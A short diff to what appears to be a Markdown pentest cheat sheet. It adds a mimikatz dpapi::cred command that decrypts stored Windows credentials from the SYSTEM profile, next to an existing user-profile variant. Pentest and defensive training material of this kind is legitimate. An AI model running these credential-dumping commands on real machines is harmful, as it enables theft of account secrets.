@@ -72,4 +72,6 @@ mimikatz dpapi::masterkey /in:"C:\Users\<username>\AppData\Roaming\Microsoft\Pro
 
 ```
 mimikatz dpapi::cred /in:"C:\Users\<username>\AppData\Local\Microsoft\Credentials\<GUID> /masterkey:<masterkey>
-``` 
+mimikatz dpapi::cred /in:"C:\Windows\System32\config\systemprofile\AppData\Local\Microsoft\Credentials\<GUID>" /masterkey:<masterkey>
+```
+
